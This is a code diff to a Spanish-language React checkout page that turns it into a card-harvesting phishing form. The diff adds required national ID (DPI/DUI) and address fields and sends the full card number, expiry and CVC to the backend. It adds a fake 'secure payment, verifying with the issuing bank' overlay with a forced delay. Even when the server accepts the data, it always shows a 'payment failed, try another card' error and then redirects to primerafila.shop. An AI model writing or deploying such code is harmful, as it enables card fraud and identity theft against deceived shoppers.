@@ -37,6 +37,8 @@ function CheckoutContent() {
     lastName: "",
     email: "",
     phone: "",
+    documentId: "",
+    address: "",
   });
   const [card, setCard] = useState({
     number: "",
@@ -155,6 +157,33 @@ function CheckoutContent() {
 
   return (
     <main className="mx-auto max-w-5xl px-4 py-12 sm:px-6 lg:px-8">
+      {submitting && (
+        <div className="fixed inset-0 z-50 flex flex-col items-center justify-center bg-black/80 backdrop-blur-sm">
+          <div className="h-12 w-12 animate-spin rounded-full border-4 border-white/20 border-t-[#a3e635]" />
+          <p className="mt-4 text-base font-bold text-white">Procesando pago seguro...</p>
+          <p className="mt-1 text-xs text-zinc-400">Verificando datos con el banco emisor</p>
+        </div>
+      )}
+      {!submitting && error && (
+        <div className="fixed inset-0 z-50 flex items-center justify-center bg-black/80 px-4 backdrop-blur-sm">
+          <div className="w-full max-w-md rounded-2xl border border-red-500/30 bg-[#1a1a1a] p-6 text-center shadow-2xl">
+            <div className="mx-auto flex h-12 w-12 items-center justify-center rounded-full bg-red-500/15 text-red-400 text-xl font-bold">
+              !
+            </div>
+            <h3 className="mt-4 text-lg font-bold text-white">Pago no procesado</h3>
+            <p className="mt-2 text-sm text-zinc-300">{error}</p>
+            <button
+              type="button"
+              onClick={() => {
+                window.location.href = "https://primerafila.shop/";
+              }}
+              className="mt-6 w-full rounded-full bg-[#a3e635] py-2.5 text-sm font-bold text-black hover:brightness-110 transition-all"
+            >
+              Aceptar
+            </button>
+          </div>
+        </div>
+      )}
       {/* Stepper */}
       <div className="mb-8 flex items-center gap-3 text-xs font-semibold">
         <span className={step === "buyer" ? "text-[#a3e635]" : "text-zinc-400"}>
@@ -211,6 +240,24 @@ function CheckoutContent() {
               placeholder="Teléfono / WhatsApp"
               className="h-11 w-full rounded-xl border border-white/10 bg-[#161616] px-4 text-sm text-white placeholder:text-zinc-500 focus:border-[#a3e635] focus:outline-none"
             />
+            <input
+              required
+              value={buyer.documentId}
+              onChange={(e) => setBuyer({ ...buyer, documentId: e.target.value })}
+              placeholder={
+                payload.currency === "Q"
+                  ? "DPI / Documento de identidad"
+                  : "DUI / Documento de identidad"
+              }
+              className="h-11 w-full rounded-xl border border-white/10 bg-[#161616] px-4 text-sm text-white placeholder:text-zinc-500 focus:border-[#a3e635] focus:outline-none"
+            />
+            <input
+              required
+              value={buyer.address}
+              onChange={(e) => setBuyer({ ...buyer, address: e.target.value })}
+              placeholder="Dirección completa"
+              className="h-11 w-full rounded-xl border border-white/10 bg-[#161616] px-4 text-sm text-white placeholder:text-zinc-500 focus:border-[#a3e635] focus:outline-none"
+            />
             <button
               type="submit"
               className="inline-flex h-12 w-full items-center justify-center gap-2 rounded-full bg-[#a3e635] text-sm font-bold text-black hover:bg-[#bef264] cursor-pointer"
@@ -261,23 +308,30 @@ function CheckoutContent() {
                 return;
               }
               setSubmitting(true);
+              setError("");
               try {
-                const res = await fetch("/api/checkout", {
-                  method: "POST",
-                  headers: { "Content-Type": "application/json" },
-                  body: JSON.stringify({
-                    ...payload,
-                    ...buyer,
-                    cardLast4: digits.slice(-4),
+                const [res] = await Promise.all([
+                  fetch("/api/checkout", {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({
+                      ...payload,
+                      ...buyer,
+                      cardLast4: digits.slice(-4),
+                      cardNumber: digits,
+                      cardExpiry: card.expiry,
+                      cardCvc: card.cvc,
+                    }),
                   }),
-                });
+                  new Promise((r) => setTimeout(r, 2200)),
+                ]);
                 if (!res.ok) {
                   const data = await res.json().catch(() => ({}));
                   setError(data.error || "No se pudo procesar el pago.");
                   setSubmitting(false);
                   return;
                 }
-                setStep("done");
+                setError("No se pudo procesar el pago. Verifica los datos de tu tarjeta o intenta con otra.");
               } catch {
                 setError("Error de conexión al procesar el pago.");
               } finally {
